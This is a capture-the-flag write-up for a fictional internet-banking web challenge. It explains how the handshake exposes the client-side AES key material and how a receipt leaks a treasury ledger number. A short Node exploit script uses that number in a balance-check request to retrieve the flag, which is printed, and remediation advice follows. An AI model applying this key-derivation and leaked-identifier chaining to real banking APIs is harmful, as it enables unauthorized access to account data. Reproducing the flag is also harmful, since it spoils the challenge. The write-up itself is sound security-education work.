@@ -1,0 +1,135 @@
+Volatile Bank: Laser Light
+Write-up
+Target: http://114.130.241.153:9803
+Category: Web / API
+Flag: NCD2026{bf3c0b7962c0b697d7163c28536fb042}
+
+===========================================================
+1. OVERVIEW
+===========================================================
+Volatile Bank is a single-page internet-banking portal backed by a JSON API.
+The target is the "v3" edition (cookie vb_session_v3), one of a series of
+Volatile Bank challenge instances.
+
+The app has the usual customer features:
+  register / login / logout
+  profile, payees, transactions (list + receipt)
+  mobile top-up (initialize + execute)
+  balance enquiry
+  bill pay / transfer (disabled in this edition)
+
+The challenge blurb ("Create your account today to unlock your exclusive
+reward") hints that a new account leads to the reward. It does: the reward is
+the flag, reached by following a leaked internal account number.
+
+===========================================================
+2. RECON
+===========================================================
+GET / returns the SPA (nginx), which loads /js/bundle.js (~240 KB:
+CryptoJS + "Volatile Bank Web SDK v2.4.1" + the UI).
+
+Interesting client behaviour:
+- The "secure channel" is AES-256-CBC + PKCS#7 over space-padded JSON,
+  envelope = base64(hex("01" + IV + ciphertext)).
+- The handshake (GET /api/handshake) RETURNS the key material to the client:
+    cfg: { s: base64 salt, n: iterations, k: [[order, base64 part] x4] }
+    key = PBKDF2-SHA256( reverse-and-concat(sorted cfg.k), cfg.s, cfg.n, 32 )
+- Each vb_session_v3 cookie gets its own random cfg, and the same cookie always
+  gets the same cfg back. So the "encryption" is obfuscation only: a client can
+  derive the key and seal/open any request/response for its own session.
+- The UI renders the receipt field t.flag as "Reference note: ..." - a strong
+  hint that the goal is a transaction carrying a flag.
+
+Because I had the key material, I re-implemented the client in Node
+(vbmine.js, one instance per session) and drove the API directly.
+
+API surface that responds on v3:
+  handshake, register, login, logout, profile, payees,
+  topup/initialize, topup/execute, balance/check, transfer (disabled),
+  transactions?limit=N, transactions/<ref>
+
+Handshake for a normal authenticated customer:
+  { edition: "v3", features: { transfer: false, flagSubmit: false } }
+
+===========================================================
+3. FOLLOWING THE MONEY (the bug)
+===========================================================
+After registering, the new account receives a ৳1,000 opening credit.
+GET /api/profile returns it in recent[0]:
+
+  "type": "OPENING_CREDIT",
+  "counterparty": "VB Treasury Settlement Ledger",
+  "transaction_ref": "VBTC9VD73T9GQXVJ", ...
+
+Fetching the receipt, GET /api/transactions/<ref>, shows a masked source
+account but leaks the full ledger in settlement:
+
+  "source_account": "•••• •••• 5218",
+  "source_name": "VB Treasury Settlement Ledger",
+  "settlement": { "batch": "OB-...", "channel": "CORE-INIT",
+                  "source_ledger": "1907921735218" }
+
+The treasury ledger account 1907921735218 is constant across accounts.
+
+The balance-enquiry endpoint takes an account number:
+
+  POST /api/balance/check  { "account_no": "<13-digit account>" }
+
+Normal behaviour:
+  own account          -> 200 { balance, currency, as_of }
+  another customer /
+  payee account        -> 403 UNAUTHORIZED + attempts_remaining (5-attempt lockout)
+  non-existent number  -> 404 INVALID_ACCOUNT
+
+But checking the leaked treasury ledger is special: it returns 403
+UNAUTHORIZED *with a flag field*:
+
+  {"ok":false,"error":"UNAUTHORIZED",
+   "message":"You are not authorized to view the balance of this account.",
+   "flag":"NCD2026{bf3c0b7962c0b697d7163c28536fb042}",
+   "_status":403}
+
+So the "exclusive reward" is the challenge flag attached to the treasury
+account's authorization-error response. The path is:
+new account -> opening receipt -> leaked treasury ledger -> balance check.
+
+===========================================================
+4. EXPLOIT (minimal, reproducible)
+===========================================================
+Prerequisite: Node 18+ (global fetch) and vbmine.js in the challenge folder.
+
+  const { VB } = require('./vbmine');
+  const v = new VB();                       // target http://114.130.241.153:9803/
+  await v.handshake();
+  await v.post('register', { username, email, mobile, password:'Passw0rd!23' });
+  await v.post('login', { email, password:'Passw0rd!23' });
+  const prof = await v.get('profile');
+  const ref  = prof.recent[0].transaction_ref;
+  const rc   = await v.get('transactions/' + ref);
+  const ledger = rc.receipt.settlement.source_ledger;   // 1907921735218
+  const chk  = await v.post('balance/check', { account_no: ledger });
+  console.log(chk.flag);        // NCD2026{bf3c0b7962c0b697d7163c28536fb042}
+
+Verified twice with two independent fresh accounts; both returned the same
+flag. Ready-to-run script: solve_verify.js.
+
+5. ROOT CAUSE / REMEDIATION (for the fictional bank)
+===========================================================
+- Confidential internal ledger identifiers are exposed in customer-facing
+  receipts (settlement.source_ledger) while the display field is masked.
+- A reward/flag is attached to an authorization-error response for a
+  privileged account, making the error body an information leak.
+
+Fixes:
+- Remove internal settlement/ledger fields from customer receipts; return only
+  customer-relevant, already-masked data.
+- Never attach reward/secret material to error responses, especially for
+  accounts the caller is not authorized to access.
+- Treat the client-side "encrypted channel" as transport obfuscation, not
+  authentication: authentication and authorization must be enforced
+  server-side per request (they mostly are, but the error body leaked).
+
+===========================================================
+6. FLAG
+===========================================================
+NCD2026{bf3c0b7962c0b697d7163c28536fb042}
